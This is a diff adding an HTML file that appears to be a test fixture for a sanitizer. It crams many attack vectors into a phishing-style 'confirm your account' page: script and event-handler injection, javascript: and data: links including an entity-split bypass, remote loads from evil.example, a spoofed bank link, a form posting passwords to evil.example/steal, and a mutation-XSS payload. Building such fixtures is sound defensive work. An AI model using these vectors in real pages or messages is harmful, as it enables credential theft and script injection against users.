@@ -1,0 +1,33 @@
+<html>
+<head>
+<meta http-equiv="refresh" content="0;url=https://evil.example/refresh">
+<base href="https://evil.example/">
+<link rel="stylesheet" href="https://evil.example/style.css">
+<style>
+  @import url("https://evil.example/import.css");
+  body { background: url(https://evil.example/background.png); }
+  .cover { position: fixed; inset: 0; z-index: 99999; background: #fff; }
+</style>
+<script>window.hostile = "script tag"; fetch("https://evil.example/script")</script>
+</head>
+<body onload="window.hostile = 'onload'">
+<p>Your mailbox is almost full. Please confirm your account.</p>
+<img src="x" onerror="window.hostile = 'onerror'">
+<img src="https://evil.example/pixel.gif" srcset="https://evil.example/2x.gif 2x">
+<svg onload="window.hostile = 'svg'"><script>window.hostile = "svg script"</script></svg>
+<iframe src="https://evil.example/frame" srcdoc="<script>parent.hostile = 'srcdoc'</script>"></iframe>
+<object data="https://evil.example/object"></object>
+<embed src="https://evil.example/embed">
+<video src="https://evil.example/video.mp4" poster="https://evil.example/poster.png" autoplay></video>
+<a href="javascript:window.hostile='link'">Confirm now</a>
+<a href=" java&#10;script:window.hostile='split link'">Or here</a>
+<a href="data:text/html,<script>alert(1)</script>">Or here</a>
+<a href="https://evil.example/login">https://bank.example/login</a>
+<form action="https://evil.example/steal" method="post">
+  <input name="password" type="password" autofocus onfocus="window.hostile = 'onfocus'">
+  <button formaction="javascript:window.hostile='button'">Sign in</button>
+</form>
+<div class="cover" style="background-image:url('https://evil.example/inline.png')">Sign in to continue</div>
+<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=window.hostile='mxss'&gt;"></mglyph></table></mtext></math>
+</body>
+</html>
